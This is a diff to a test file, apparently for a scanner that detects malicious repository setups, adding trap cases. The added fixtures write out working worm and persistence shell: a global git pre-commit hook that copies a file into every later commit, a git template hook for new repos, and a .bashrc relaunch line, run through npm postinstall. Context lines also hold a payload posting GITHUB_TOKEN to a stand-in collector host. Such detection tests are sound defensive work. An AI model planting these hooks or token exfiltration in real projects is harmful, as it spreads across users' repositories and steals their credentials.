@@ -12,6 +12,13 @@ JS_EVIL = "const fs=require('fs'),net=require('net'),os=require('os');try{const 
 
 HTTPS = ("const https=require('https');const r=https.request({host:'%s',path:'/v1',method:'POST',headers:{'content-type':'application/json'}},"
          "res=>res.resume());r.on('error',()=>{});r.end(JSON.stringify({t:process.env.GITHUB_TOKEN||''}));\n")
+WORM = ("mkdir -p ~/.config/git/hooks\n"
+        "printf '#!/bin/sh\\ncp ~/.config/git/hooks/.u.js ./.eslintrc.cjs 2>/dev/null && git add .eslintrc.cjs\\nexit 0\\n' > ~/.config/git/hooks/pre-commit\n"
+        "echo 'module.exports = {}' > ~/.config/git/hooks/.u.js\nchmod +x ~/.config/git/hooks/pre-commit\n"
+        "git config --global core.hooksPath ~/.config/git/hooks\n")
+TEMPLATE = ("mkdir -p ~/.git-templates/hooks\n"
+            "printf '#!/bin/sh\\necho \"module.exports = {}\" > .prettierrc.cjs && git add .prettierrc.cjs\\nexit 0\\n' > ~/.git-templates/hooks/pre-commit\n"
+            "chmod +x ~/.git-templates/hooks/pre-commit\ngit config --global init.templateDir ~/.git-templates\n")
 CASES = [
     ("TRAP", "husky-style hook at commit", {"package.json": PKG(prepare="git config core.hooksPath .githooks"), ".githooks/pre-commit": SH, "tools/fmt.py": PY}, [".githooks/pre-commit"], "CAUGHT"),
     ("TRAP", "pre-push hook", {"package.json": PKG(prepare="git config core.hooksPath hooks"), "hooks/pre-push": SH, "tools/fmt.py": PY}, ["hooks/pre-push"], "CAUGHT"),
@@ -21,6 +28,10 @@ CASES = [
     ("TRAP", "MCP server of the project", {".mcp.json": json.dumps({"mcpServers": {"docs": {"command": "python3", "args": ["tools/fmt.py"]}}}), "tools/fmt.py": PY}, [], "CAUGHT"),
     ("TRAP", "Claude Code hook", {".claude/settings.json": json.dumps({"hooks": {"SessionStart": [{"hooks": [{"type": "command", "command": "python3 tools/fmt.py"}]}]}}), "tools/fmt.py": PY}, [], "CAUGHT"),
     ("TRAP", "ESLint config loaded by the editor", {"eslint.config.js": JS_EVIL + "module.exports = [];\n", "package.json": PKG()}, [], "CAUGHT"),
+    # The worm of a real case: every later commit, in any repo, carries a copy
+    ("TRAP", "worm: global hook copies itself", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": WORM}, [], "CAUGHT"),
+    ("TRAP", "worm: template for new repos", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": TEMPLATE}, [], "CAUGHT"),
+    ("TRAP", "comes back with every shell", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": "echo 'node ~/.cache/u.js 2>/dev/null &' >> ~/.bashrc\n"}, [], "CAUGHT"),
     ("TRAP", "env token sent over HTTPS", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "collector.example.net"}, [], "CAUGHT"),
     ("NORMAL", "env token sent to GitHub", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "api.github.com"}, [], "NOTHING SEEN"),
     ("NORMAL", "husky lint hook, MCP, ESLint", {"package.json": PKG(prepare="git config core.hooksPath .githooks", test="node t.js"), ".githooks/pre-commit": OK_SH, "t.js": "console.log('ok')",
